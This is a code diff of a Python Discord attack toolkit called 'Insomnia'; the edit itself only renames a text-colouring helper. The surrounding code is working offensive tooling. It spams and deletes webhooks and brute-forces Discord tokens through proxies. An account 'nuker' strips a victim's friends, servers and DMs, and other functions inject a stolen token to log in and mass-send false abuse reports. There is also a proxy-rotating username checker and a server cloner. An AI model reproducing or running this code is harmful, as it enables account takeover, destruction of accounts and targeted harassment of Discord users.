@@ -11,7 +11,8 @@
 import time, urllib.request, urllib.error, urllib.parse, json, requests, random, string, threading, webbrowser, os, concurrent.futures
 from modules.selfbot import selfbot_menu
 from datetime import datetime, timezone
-from core.display import Colors, Colorate, get_inpt, Theme
+from core.display import Colors, get_inpt, Theme
+from core.terminal import horizontal
 
 def _snd(url, d, m='POST'):
     try:
@@ -29,19 +30,19 @@ def webhook_spam(url, msg, amt=10):
     for i in range(amt):
         st = _snd(url, p)
         if st in [200, 204]:
-            print(Colorate.Horizontal(cl["head"], f"  [>] Sent {i+1}/{amt}"))
+            print(horizontal(cl["head"], f"  [>] Sent {i+1}/{amt}"))
             sc += 1
-        else: print(Colorate.Horizontal(cl["num"], f"  [!] Failed {i+1}"))
+        else: print(horizontal(cl["num"], f"  [!] Failed {i+1}"))
         time.sleep(0.15) 
-    print(Colorate.Horizontal(cl["head"], f"\n  [=] Done: {sc} hits."))
+    print(horizontal(cl["head"], f"\n  [=] Done: {sc} hits."))
     input("  Press enter...")
 
 def webhook_delete(url):
     cl = Theme.get_colors()
     print("\n  [+] Deleting hook...")
     res = _snd(url, {}, m='DELETE')
-    if res in [200, 204]: print(Colorate.Horizontal(cl["head"], "  [>] Erased."))
-    else: print(Colorate.Horizontal(cl["num"], "  [!] Error deleting."))
+    if res in [200, 204]: print(horizontal(cl["head"], "  [>] Erased."))
+    else: print(horizontal(cl["num"], "  [!] Error deleting."))
     input("  Press enter...")
 
 def id_to_token():
@@ -52,7 +53,7 @@ def id_to_token():
         half = base64.b64encode(str(uid).encode()).decode().rstrip('=')
     except:
         half = "???"
-    print(Colorate.Horizontal(cl["head"], f"  [+] scraped half token: {half}"))
+    print(horizontal(cl["head"], f"  [+] scraped half token: {half}"))
     ans = get_inpt("Want to bruteforce the other half?: y/n ")
     if ans.lower() == 'y':
         import random, string, time, requests, threading
@@ -69,11 +70,11 @@ def id_to_token():
                 with open(proxies_file, "r", encoding="utf-8") as f:
                     proxies_list = [line.strip() for line in f if line.strip() and not line.startswith("#")]
             if not proxies_list:
-                print(Colorate.Horizontal(cl["num"], f"  [!] No proxies found in {proxies_file}."))
+                print(horizontal(cl["num"], f"  [!] No proxies found in {proxies_file}."))
                 get_inpt("  Press Enter...")
                 return
             proxies_list = list(set(proxies_list))
-            print(Colorate.Horizontal(cl["head"], f"  [+] Loaded {len(proxies_list)} proxies from {proxies_file}."))
+            print(horizontal(cl["head"], f"  [+] Loaded {len(proxies_list)} proxies from {proxies_file}."))
         
         default_threads = 50 if use_proxies else 10
         threads_inpt = get_inpt(f"Threads (default {default_threads}) [High threads at your own risk]: ")
@@ -83,7 +84,7 @@ def id_to_token():
             threads = default_threads
         
         chars = string.ascii_letters + string.digits + "-_"
-        print(Colorate.Horizontal(cl["num"], "  [>] Starting brute force (Ctrl+C to stop)..."))
+        print(horizontal(cl["num"], "  [>] Starting brute force (Ctrl+C to stop)..."))
         api_url = "https://discord.com/api/v10/users/@me"
         found = False
         attempts = 0
@@ -132,21 +133,21 @@ def id_to_token():
                     attempts += 1
                     if response.status_code == 200:
                         found = True
-                        print(Colorate.Horizontal(cl["success"], f"  [!!!] VALID TOKEN FOUND: {guess}"))
-                        print(Colorate.Horizontal(cl["success"], f"  [!!!] User data: {response.json()}"))
+                        print(horizontal(cl.get("success", cl["head"]), f"  [!!!] VALID TOKEN FOUND: {guess}"))
+                        print(horizontal(cl.get("success", cl["head"]), f"  [!!!] User data: {response.json()}"))
                         return True
                     elif response.status_code == 401:
                         invalid_count += 1
-                        print(Colorate.Horizontal(cl["txt"], f"  [~] Attempt {attempts} | Invalid: {formatted_token}"))
+                        print(horizontal(cl["txt"], f"  [~] Attempt {attempts} | Invalid: {formatted_token}"))
                         return False
                     elif response.status_code == 429:
                         ratelimit_count += 1
-                        print(Colorate.Horizontal(cl["num"], f"  [!] Attempt {attempts} | RateLimited: {formatted_token}"))
+                        print(horizontal(cl["num"], f"  [!] Attempt {attempts} | RateLimited: {formatted_token}"))
                         time.sleep(random.uniform(1, 3)) 
                         return False
                     else:
                         error_count += 1
-                        print(Colorate.Horizontal(cl["head"], f"  [?] Attempt {attempts} | Error ({response.status_code}): {formatted_token}"))
+                        print(horizontal(cl["head"], f"  [?] Attempt {attempts} | Error ({response.status_code}): {formatted_token}"))
                         return False
             except requests.exceptions.RequestException as e:
                 with print_lock:
@@ -154,7 +155,7 @@ def id_to_token():
                     error_count += 1
                     parts = guess.split('.')
                     formatted_token = f"{parts[0]}:{parts[1][:4]}...{parts[2][-4:]}" if len(parts) >= 3 else guess[:10] + "..." + guess[-4:] if len(guess) > 14 else guess
-                    print(Colorate.Horizontal(cl["head"], f"  [?] Attempt {attempts} | Error: {formatted_token}"))
+                    print(horizontal(cl["head"], f"  [?] Attempt {attempts} | Error: {formatted_token}"))
                 return False
         try:
             with ThreadPoolExecutor(max_workers=threads) as executor:
@@ -173,27 +174,27 @@ def id_to_token():
                     time.sleep(0.001)
                     
         except KeyboardInterrupt:
-            print(Colorate.Horizontal(cl["num"], f"\n  [!] Stopped. Total attempts: {attempts}"))
-        print(Colorate.Horizontal(cl["num"], f"  [!] Completed. Total attempts: {attempts} | Invalid tokens: {invalid_count} | Rate limited: {ratelimit_count} | Errors: {error_count}"))
-        input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], f"\n  [!] Stopped. Total attempts: {attempts}"))
+        print(horizontal(cl["num"], f"  [!] Completed. Total attempts: {attempts} | Invalid tokens: {invalid_count} | Rate limited: {ratelimit_count} | Errors: {error_count}"))
+        input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def server_info_lookup(inv):
     cl = Theme.get_colors()
-    print(Colorate.Horizontal(cl["head"], "  [+] Fetching server..."))
+    print(horizontal(cl["head"], "  [+] Fetching server..."))
     try:
         c = inv.split("/")[-1] if "/" in inv else inv
         r = requests.get(f"https://discord.com/api/v9/invites/{c}")
         if r.status_code == 200:
             d = r.json()
             g = d.get("guild", {})
-            print(Colorate.Horizontal(cl["num"], "  [=] Name: ") + Colorate.Horizontal(cl["txt"], str(g.get("name"))))
-            print(Colorate.Horizontal(cl["num"], "  [=] ID: ") + Colorate.Horizontal(cl["txt"], str(g.get("id"))))
+            print(horizontal(cl["num"], "  [=] Name: ") + horizontal(cl["txt"], str(g.get("name"))))
+            print(horizontal(cl["num"], "  [=] ID: ") + horizontal(cl["txt"], str(g.get("id"))))
             if "inviter" in d:
                 i = d["inviter"]
-                print(Colorate.Horizontal(cl["num"], "  [=] Inviter: ") + Colorate.Horizontal(cl["txt"], f"{i.get('username')} ({i.get('id')})"))
-        else: print(Colorate.Horizontal(cl["num"], "  [!] Invalid invite."))
-    except: print(Colorate.Horizontal(cl["num"], "  [!] Error."))
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+                print(horizontal(cl["num"], "  [=] Inviter: ") + horizontal(cl["txt"], f"{i.get('username')} ({i.get('id')})"))
+        else: print(horizontal(cl["num"], "  [!] Invalid invite."))
+    except: print(horizontal(cl["num"], "  [!] Error."))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def nitro_generator(tc=1):
     from modules.nitrogen import start_generator
@@ -202,39 +203,39 @@ def nitro_generator(tc=1):
 def bot_invite_gen(bid):
     cl = Theme.get_colors()
     l = f"https://discord.com/oauth2/authorize?client_id={bid}&scope=bot&permissions=8"
-    print(Colorate.Horizontal(cl["head"], f"  [>] Link: {l}"))
-    if input(Colorate.Horizontal(cl["num"], "  Open? (y/n): ")).lower() == 'y': webbrowser.open(l)
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+    print(horizontal(cl["head"], f"  [>] Link: {l}"))
+    if input(horizontal(cl["num"], "  Open? (y/n): ")).lower() == 'y': webbrowser.open(l)
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def token_info(tk):
     cl = Theme.get_colors()
-    print(Colorate.Horizontal(cl["head"], "  [+] Fetching account..."))
+    print(horizontal(cl["head"], "  [+] Fetching account..."))
     h = {"Authorization": tk, "Content-Type": "application/json"}
     try:
         r = requests.get("https://discord.com/api/v9/users/@me", headers=h)
         if r.status_code != 200:
-            print(Colorate.Horizontal(cl["num"], "  [!] Invalid Token."))
+            print(horizontal(cl["num"], "  [!] Invalid Token."))
             return
         j = r.json()
         un = f"{j.get('username')}#{j.get('discriminator')}"
         nit = {1:"Classic",2:"Boost",3:"Basic"}.get(j.get("premium_type", 0), "None")
         ln = "  " + "─" * 50
-        print(Colorate.Horizontal(cl["head"], ln))
+        print(horizontal(cl["head"], ln))
         for k, v in [("User",un),("ID",j.get("id")),("Email",j.get("email","N/A")),("Phone",j.get("phone","N/A")),("Nitro",nit)]:
-            print(Colorate.Horizontal(cl["num"], f"  [>] {k:<10}: ") + Colorate.Horizontal(cl["txt"], str(v)))
-        print(Colorate.Horizontal(cl["main"], ln))
-    except: print(Colorate.Horizontal(cl["num"], "  [!] Failed."))
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter..."))
+            print(horizontal(cl["num"], f"  [>] {k:<10}: ") + horizontal(cl["txt"], str(v)))
+        print(horizontal(cl["head"], ln))
+    except: print(horizontal(cl["num"], "  [!] Failed."))
+    input(horizontal(cl["head"], "\n  Press Enter..."))
 
 def token_login(tk):
     cl = Theme.get_colors()
-    print(Colorate.Horizontal(cl["head"], "  [+] Initializing automated login via ChromeDriver..."))
+    print(horizontal(cl["head"], "  [+] Initializing automated login via ChromeDriver..."))
     try:
         from selenium import webdriver
         from selenium.webdriver.chrome.service import Service
         from webdriver_manager.chrome import ChromeDriverManager
         
-        print(Colorate.Horizontal(cl["num"], "  [>] Starting Chrome..."))
+        print(horizontal(cl["num"], "  [>] Starting Chrome..."))
         opts = webdriver.ChromeOptions()
         opts.add_experimental_option("detach", True)
         opts.add_argument("--log-level=3")
@@ -242,7 +243,7 @@ def token_login(tk):
         driver = webdriver.Chrome(service=Service(ChromeDriverManager().install()), options=opts)
         driver.get("https://discord.com/login")
         
-        print(Colorate.Horizontal(cl["num"], "  [>] Injecting token..."))
+        print(horizontal(cl["num"], "  [>] Injecting token..."))
         script = f"""
             function login(token) {{
                 setInterval(() => {{
@@ -255,10 +256,10 @@ def token_login(tk):
             login("{tk}")
         """
         driver.execute_script(script)
-        print(Colorate.Horizontal(cl["head"], "  [=] Login successful. Browser window is active."))
+        print(horizontal(cl["head"], "  [=] Login successful. Browser window is active."))
     except Exception as e:
-        print(Colorate.Horizontal(cl["num"], f"  [!] Automated login failed: {e}"))
-        print(Colorate.Horizontal(cl["txt"], "  [~] Falling back to manual method..."))
+        print(horizontal(cl["num"], f"  [!] Automated login failed: {e}"))
+        print(horizontal(cl["txt"], "  [~] Falling back to manual method..."))
         script = """
         function login(token) {
             setInterval(() => {
@@ -269,30 +270,30 @@ def token_login(tk):
             }, 2500);
         }
         """
-        print(Colorate.Horizontal(cl["num"], "  [!] MANUAL INSTRUCTIONS:"))
-        print(Colorate.Horizontal(cl["txt"], "  1. Open Discord in your browser."))
-        print(Colorate.Horizontal(cl["txt"], "  2. Press F12 to open Developer Tools."))
-        print(Colorate.Horizontal(cl["txt"], "  3. Go to the 'Console' tab."))
-        print(Colorate.Horizontal(cl["txt"], "  4. Paste the following command and press Enter:\n"))
-        print(Colorate.Horizontal(cl["head"], f"  login(\"{tk}\")"))
+        print(horizontal(cl["num"], "  [!] MANUAL INSTRUCTIONS:"))
+        print(horizontal(cl["txt"], "  1. Open Discord in your browser."))
+        print(horizontal(cl["txt"], "  2. Press F12 to open Developer Tools."))
+        print(horizontal(cl["txt"], "  3. Go to the 'Console' tab."))
+        print(horizontal(cl["txt"], "  4. Paste the following command and press Enter:\n"))
+        print(horizontal(cl["head"], f"  login(\"{tk}\")"))
         print(f"\n  {script}")
         webbrowser.open("https://discord.com/login")
     
-    input(Colorate.Horizontal(cl["head"], "\n  Press Enter once done..."))
+    input(horizontal(cl["head"], "\n  Press Enter once done..."))
 
 def token_nuker(tk):
     cl = Theme.get_colors()
-    print(Colorate.Horizontal(cl["num"], "  [!] WARNING: This will destroy the account. Continue? (y/n)"))
+    print(horizontal(cl["num"], "  [!] WARNING: This will destroy the account. Continue? (y/n)"))
     if get_inpt(">").lower() != 'y': return
     h = {"Authorization": tk}
-    print(Colorate.Horizontal(cl["head"], "  [+] Nuke started (Chaos Mode Enabled)..."))
+    print(horizontal(cl["head"], "  [+] Nuke started (Chaos Mode Enabled)..."))
     
     _active = True
 
     def _log_nuke(m, success=True, warn=False):
         col = cl["head"] if success else (cl["num"] if warn else cl["num"])
         sym = "+" if success else ("!" if not warn else "~")
-        print(Colorate.Horizontal(col, f"  [{sym}] {m}"))
+        print(horizontal(col, f"  [{sym}] {m}"))
 
     def _req(m, url, d=None, msg="Action", retries=3):
         for _ in range(retries):
@@ -324,7 +325,7 @@ def token_nuker(tk):
         threading.Thread(target=_flicker, daemon=True).start()
         _log_nuke("Chaos Flicker started.")
 
-        print(Colorate.Horizontal(cl["head"], "\n  [ PHASE 1 ] Removing Friends..."))
+        print(horizontal(cl["head"], "\n  [ PHASE 1 ] Removing Friends..."))
         try:
             fs = requests.get("https://discord.com/api/v9/users/@me/relationships", headers=h).json()
             if isinstance(fs, list):
@@ -333,7 +334,7 @@ def token_nuker(tk):
                     concurrent.futures.wait(futures)
         except: pass
 
-        print(Colorate.Horizontal(cl["head"], "\n  [ PHASE 2 ] Leaving/Deleting Guilds..."))
+        print(horizontal(cl["head"], "\n  [ PHASE 2 ] Leaving/Deleting Guilds..."))
         try:
             gs = requests.get("https://discord.com/api/v9/users/@me/guilds", headers=h).json()
             if isinstance(gs, list):
@@ -347,7 +348,7 @@ def token_nuker(tk):
                     concurrent.futures.wait(futures)
         except: pass
 
-        print(Colorate.Horizontal(cl["head"], "\n  [ PHASE 3 ] Closing DMs..."))
+        print(horizontal(cl["head"], "\n  [ PHASE 3 ] Closing DMs..."))
         try:
             cs = requests.get("https://discord.com/api/v9/users/@me/channels", headers=h).json()
             if isinstance(cs, list):
@@ -358,20 +359,20 @@ def token_nuker(tk):
 
         _active = False
         time.sleep(1)
-        print(Colorate.Horizontal(cl["head"], "\n  [ PHASE 4 ] Finalizing..."))
+        print(horizontal(cl["head"], "\n  [ PHASE 4 ] Finalizing..."))
         _req("PATCH", "https://discord.com/api/v9/users/@me/settings", {"theme": "light", "locale": "ja", "custom_status": {"text": "Nuked by Insomnia"}}, "Set Final White/JP Mode")
         
-        print(Colorate.Horizontal(cl["head"], "\n  [=] Nuke completed successfully."))
+        print(horizontal(cl["head"], "\n  [=] Nuke completed successfully."))
         input("  Press Enter...")
 
     threading.Thread(target=_run).start()
-    print(Colorate.Horizontal(cl["head"], "  [>] Nuke in progress..."))
+    print(horizontal(cl["head"], "  [>] Nuke in progress..."))
     input("  Press Enter...")
 
 def token_rotator(tk):
     cl = Theme.get_colors()
     st = get_inpt("Statuses (sep by comma):").split(",")
-    print(Colorate.Horizontal(cl["head"], "  [+] Rotating status... (Ctrl+C to stop)"))
+    print(horizontal(cl["head"], "  [+] Rotating status... (Ctrl+C to stop)"))
     try:
         while True:
             for s in st:
@@ -382,10 +383,10 @@ def token_rotator(tk):
 def token_onliner():
     cl = Theme.get_colors()
     if not os.path.exists("input/tokens.txt"):
-        print(Colorate.Horizontal(cl["num"], "  [!] input/tokens.txt not found."))
+        print(horizontal(cl["num"], "  [!] input/tokens.txt not found."))
         return
     with open("input/tokens.txt", "r") as f: tks = [l.strip() for l in f if l.strip()]
-    print(Colorate.Horizontal(cl["head"], f"  [+] Onlining {len(tks)} tokens..."))
+    print(horizontal(cl["head"], f"  [+] Onlining {len(tks)} tokens..."))
     def _online(tk):
         import websocket
         try:
@@ -397,29 +398,29 @@ def token_onliner():
                 time.sleep(30)
         except: pass
     for t in tks: threading.Thread(target=_online, args=(t,), daemon=True).start()
-    input(Colorate.Horizontal(cl["head"], "  [>] Tokens are online. Press Enter to stop..."))
+    input(horizontal(cl["head"], "  [>] Tokens are online. Press Enter to stop..."))
 
 def discord_username_checker():
     import random, string, requests, time, os, threading
     from datetime import datetime
     from concurrent.futures import ThreadPoolExecutor, as_completed
-    from core.display import Theme, Colorate, Colors, clr, get_inpt
+    from core.display import Theme, Colors, clr, get_inpt
 
     cl = Theme.get_colors()
 
     while True:
         clr()
-        print(Colorate.Horizontal(cl["head"], "  [ DISCORD USERNAME CHECKER ]\n"))
-        print(Colorate.Horizontal(cl["num"], "  [1] ") + Colorate.Horizontal(cl["txt"], "Generate Usernames"))
-        print(Colorate.Horizontal(cl["num"], "  [2] ") + Colorate.Horizontal(cl["txt"], "Check Usernames"))
-        print(Colorate.Horizontal(cl["num"], "  [3] ") + Colorate.Horizontal(cl["txt"], "Return"))
+        print(horizontal(cl["head"], "  [ DISCORD USERNAME CHECKER ]\n"))
+        print(horizontal(cl["num"], "  [1] ") + horizontal(cl["txt"], "Generate Usernames"))
+        print(horizontal(cl["num"], "  [2] ") + horizontal(cl["txt"], "Check Usernames"))
+        print(horizontal(cl["num"], "  [3] ") + horizontal(cl["txt"], "Return"))
         choice = get_inpt("insomnia@username_checker:~# ").strip()
 
         if choice == "1":
-            print(Colorate.Horizontal(cl["num"], "  Which kind of usernames to generate? [5L, 5C, 4L, 4C, 3L, 3C]"))
+            print(horizontal(cl["num"], "  Which kind of usernames to generate? [5L, 5C, 4L, 4C, 3L, 3C]"))
             username_type = get_inpt("  > ").strip().upper()
 
-            print(Colorate.Horizontal(cl["num"], "  Allow . and _ ? [y/n]"))
+            print(horizontal(cl["num"], "  Allow . and _ ? [y/n]"))
             allow_special = get_inpt("  > ").strip().lower() == "y"
 
             letters = string.ascii_lowercase
@@ -444,7 +445,7 @@ def discord_username_checker():
             elif username_type == "3C":
                 length = 3
             else:
-                print(Colorate.Horizontal(cl["num"], "  Invalid option."))
+                print(horizontal(cl["num"], "  Invalid option."))
                 get_inpt("  Press Enter...")
                 continue
 
@@ -485,7 +486,7 @@ def discord_username_checker():
                 for username in username_list:
                     f.write(username + "\n")
 
-            print(Colorate.Horizontal(cl["head"], f"  {len(usernames)} valid Discord usernames saved to '{output_file}'."))
+            print(horizontal(cl["head"], f"  {len(usernames)} valid Discord usernames saved to '{output_file}'."))
             get_inpt("  Press Enter...")
 
         elif choice == "2":
@@ -619,7 +620,7 @@ def discord_username_checker():
 
                 while isinstance(result, tuple) and result[0] == "rate_limited":
                     retry_after = result[1]
-                    safe_print(Colorate.Horizontal(cl["num"], f"  [!] Rate limited, waiting {retry_after}s..."))
+                    safe_print(horizontal(cl["num"], f"  [!] Rate limited, waiting {retry_after}s..."))
                     time.sleep(retry_after)
                     result = check_username(username, proxy)
 
@@ -628,31 +629,31 @@ def discord_username_checker():
                     current = state["checked_count"]
 
                 if result is True:
-                    safe_print(Colorate.Horizontal(cl["head"], f"  [+] Available: {username} ({current}/{state['total_usernames']})"))
+                    safe_print(horizontal(cl["head"], f"  [+] Available: {username} ({current}/{state['total_usernames']})"))
                     with results_lock: state["available_list"].append(username)
                     send_webhook(username)
                 elif result is False:
-                    safe_print(Colorate.Horizontal(cl["num"], f"  [-] Taken: {username} ({current}/{state['total_usernames']})"))
+                    safe_print(horizontal(cl["num"], f"  [-] Taken: {username} ({current}/{state['total_usernames']})"))
                 elif result == "proxy_error":
-                    safe_print(Colorate.Horizontal(cl["num"], f"  [!] Proxy Error for {username}"))
+                    safe_print(horizontal(cl["num"], f"  [!] Proxy Error for {username}"))
                 else:
-                    safe_print(Colorate.Horizontal(cl["num"], f"  [!] Error checking {username}"))
+                    safe_print(horizontal(cl["num"], f"  [!] Error checking {username}"))
 
                 time.sleep(delay_seconds)
 
-            print(Colorate.Horizontal(cl["head"], "\n  [ DISCORD USERNAME CHECKER ]\n"))
+            print(horizontal(cl["head"], "\n  [ DISCORD USERNAME CHECKER ]\n"))
 
             usernames = load_file(usernames_file)
             proxies_raw = load_file(proxies_file)
 
             if not proxies_raw:
-                print(Colorate.Horizontal(cl["num"], f"  [!] Proxies not found in {proxies_file}."))
-                print(Colorate.Horizontal(cl["txt"], "  Please add your HTTP/SOCKS proxies to this file to prevent rate limits and bans."))
+                print(horizontal(cl["num"], f"  [!] Proxies not found in {proxies_file}."))
+                print(horizontal(cl["txt"], "  Please add your HTTP/SOCKS proxies to this file to prevent rate limits and bans."))
                 get_inpt("  Press Enter...")
                 continue
 
             if not usernames:
-                print(Colorate.Horizontal(cl["num"], f"  [!] No usernames found in {usernames_file}."))
+                print(horizontal(cl["num"], f"  [!] No usernames found in {usernames_file}."))
                 get_inpt("  Press Enter...")
                 continue
 
@@ -660,14 +661,14 @@ def discord_username_checker():
             proxy_pool = [p for p in (parse_proxy(x) for x in proxies_raw) if p]
             
             if not proxy_pool:
-                print(Colorate.Horizontal(cl["num"], "  [!] No valid proxies parsed. Please check your proxies.txt format."))
+                print(horizontal(cl["num"], "  [!] No valid proxies parsed. Please check your proxies.txt format."))
                 get_inpt("  Press Enter...")
                 continue
 
-            print(Colorate.Horizontal(cl["txt"], f"  Usernames: {state['total_usernames']}"))
-            print(Colorate.Horizontal(cl["txt"], f"  Proxies: {len(proxy_pool)}"))
-            print(Colorate.Horizontal(cl["txt"], f"  Threads: {threads}"))
-            print(Colorate.Horizontal(cl["txt"], f"  Delay: {delay_seconds}s\n"))
+            print(horizontal(cl["txt"], f"  Usernames: {state['total_usernames']}"))
+            print(horizontal(cl["txt"], f"  Proxies: {len(proxy_pool)}"))
+            print(horizontal(cl["txt"], f"  Threads: {threads}"))
+            print(horizontal(cl["txt"], f"  Delay: {delay_seconds}s\n"))
 
             start_time = time.time()
 
@@ -682,16 +683,16 @@ def discord_username_checker():
 
             elapsed = (time.time() - start_time) / 60
 
-            print(Colorate.Horizontal(cl["head"], "\n  [=] Checker Finished"))
-            print(Colorate.Horizontal(cl["txt"], f"  Checked: {state['checked_count']}"))
-            print(Colorate.Horizontal(cl["txt"], f"  Elapsed: {elapsed:.1f}m"))
-            print(Colorate.Horizontal(cl["head"], f"  Available: {len(state['available_list'])}"))
+            print(horizontal(cl["head"], "\n  [=] Checker Finished"))
+            print(horizontal(cl["txt"], f"  Checked: {state['checked_count']}"))
+            print(horizontal(cl["txt"], f"  Elapsed: {elapsed:.1f}m"))
+            print(horizontal(cl["head"], f"  Available: {len(state['available_list'])}"))
 
             if state['available_list']:
                 if not os.path.exists("output"): os.makedirs("output")
                 with open("output/available_usernames.txt", "w", encoding="utf-8") as f:
                     f.write("\n".join(state['available_list']))
-                print(Colorate.Horizontal(cl["txt"], "  Saved to output/available_usernames.txt"))
+                print(horizontal(cl["txt"], "  Saved to output/available_usernames.txt"))
             
             get_inpt("  Press Enter...")
             
@@ -700,7 +701,7 @@ def discord_username_checker():
 
 def discord_report_bot():
     cl = Theme.get_colors()
-    print(Colorate.Horizontal(cl["head"], "  [ DISCORD REPORT BOT ]\n"))
+    print(horizontal(cl["head"], "  [ DISCORD REPORT BOT ]\n"))
     tk = get_inpt("Token:")
     gid = get_inpt("Guild ID:")
     cid = get_inpt("Channel ID:")
@@ -711,44 +712,44 @@ def discord_report_bot():
     rsn = rsn_map.get(get_inpt("Reason (1-5):"), 1)
     
     amt = int(get_inpt("Amount (100):") or 100)
-    print(Colorate.Horizontal(cl["num"], f"\n  [!] Initializing {amt} reports..."))
+    print(horizontal(cl["num"], f"\n  [!] Initializing {amt} reports..."))
     
     def _do_report():
         try:
             h = {"Authorization": tk, "Content-Type": "application/json", "User-Agent": "Discord/21295 CFNetwork/1128.0.1 Darwin/19.6.0"}
             payload = {"channel_id": cid, "message_id": mid, "guild_id": gid, "reason": rsn}
             r = requests.post("https://discordapp.com/api/v8/report", headers=h, json=payload)
-            if r.status_code == 201: print(Colorate.Horizontal(cl["head"], "  [+] Report successfully sent!"))
-            else: print(Colorate.Horizontal(cl["num"], f"  [!] Error {r.status_code}: {r.text[:50]}"))
+            if r.status_code == 201: print(horizontal(cl["head"], "  [+] Report successfully sent!"))
+            else: print(horizontal(cl["num"], f"  [!] Error {r.status_code}: {r.text[:50]}"))
         except: pass
 
     for _ in range(amt):
         threading.Thread(target=_do_report, daemon=True).start()
         time.sleep(0.05)
 
-    input(Colorate.Horizontal(cl["head"], "\n  Reports are being sent. Press Enter to return..."))
+    input(horizontal(cl["head"], "\n  Reports are being sent. Press Enter to return..."))
     
 def discord_server_cloner(tk):
     cl = Theme.get_colors()
-    print(Colorate.Horizontal(cl["head"], "  [ DISCORD SERVER CLONER ]\n"))
+    print(horizontal(cl["head"], "  [ DISCORD SERVER CLONER ]\n"))
     src = get_inpt("Source Guild ID:")
     dst = get_inpt("Target Guild ID:")
     h = {"Authorization": tk, "Content-Type": "application/json"}
     def _get(ep): return requests.get(f"https://discord.com/api/v9{ep}", headers=h)
     def _post(ep, d): return requests.post(f"https://discord.com/api/v9{ep}", headers=h, json=d)
     def _delete(ep): return requests.delete(f"https://discord.com/api/v9{ep}", headers=h)
-    print(Colorate.Horizontal(cl["num"], "  [>] Fetching source data..."))
+    print(horizontal(cl["num"], "  [>] Fetching source data..."))
     r_roles = _get(f"/guilds/{src}/roles")
     r_chans = _get(f"/guilds/{src}/channels")
     if r_roles.status_code != 200 or r_chans.status_code != 200:
-        print(Colorate.Horizontal(cl["num"], "  [!] Error fetching guild data. Check IDs/Token permissions."))
+        print(horizontal(cl["num"], "  [!] Error fetching guild data. Check IDs/Token permissions."))
         input("\n  Press Enter...")
         return
     roles = r_roles.json()
     chans = sorted(r_chans.json(), key=lambda x: x.get("position", 0))
-    print(Colorate.Horizontal(cl["head"], f"  [+] Found {len(roles)} roles and {len(chans)} channels."))
+    print(horizontal(cl["head"], f"  [+] Found {len(roles)} roles and {len(chans)} channels."))
     if get_inpt("Clear target guild first? (y/n):").lower() == 'y':
-        print(Colorate.Horizontal(cl["num"], "  [!] Clearing target..."))
+        print(horizontal(cl["num"], "  [!] Clearing target..."))
         target_chans_req = _get(f"/guilds/{dst}/channels")
         if target_chans_req.status_code == 200:
             target_chans = target_chans_req.json()
@@ -762,15 +763,15 @@ def discord_server_cloner(tk):
                 if r["name"] != "@everyone":
                     _delete(f"/guilds/{dst}/roles/{r['id']}")
                     time.sleep(0.3)
-    print(Colorate.Horizontal(cl["head"], "  [+] Cloning Roles..."))
+    print(horizontal(cl["head"], "  [+] Cloning Roles..."))
     for r in reversed(roles):
         if r["name"] == "@everyone": continue
         p = {"name": r["name"], "permissions": r["permissions"], "color": r["color"], "hoist": r["hoist"], "mentionable": r["mentionable"]}
         _post(f"/guilds/{dst}/roles", p)
-        print(Colorate.Horizontal(cl["txt"], f"  [>] Created role: {r['name']}"))
+        print(horizontal(cl["txt"], f"  [>] Created role: {r['name']}"))
         time.sleep(0.5)
 
-    print(Colorate.Horizontal(cl["head"], "  [+] Cloning Categories & Channels..."))
+    print(horizontal(cl["head"], "  [+] Cloning Categories & Channels..."))
     cat_map = {} 
     
     for c in chans:
@@ -779,7 +780,7 @@ def discord_server_cloner(tk):
             res = _post(f"/guilds/{dst}/channels", p)
             if res.status_code in [200, 201]:
                 cat_map[c["id"]] = res.json()["id"]
-                print(Colorate.Horizontal(cl["txt"], f"  [>] Created category: {c['name']}"))
+                print(horizontal(cl["txt"], f"  [>] Created category: {c['name']}"))
             time.sleep(0.5)
 
     for c in chans:
@@ -790,8 +791,8 @@ def discord_server_cloner(tk):
             
             res = _post(f"/guilds/{dst}/channels", p)
             if res.status_code in [200, 201]:
-                print(Colorate.Horizontal(cl["txt"], f"  [>] Created channel: {c['name']}"))
+                print(horizontal(cl["txt"], f"  [>] Created channel: {c['name']}"))
             time.sleep(0.5)
 
-    print(Colorate.Horizontal(cl["head"], "\n  [=] Cloning process finished."))
+    print(horizontal(cl["head"], "\n  [=] Cloning process finished."))
     input("  Press Enter...")
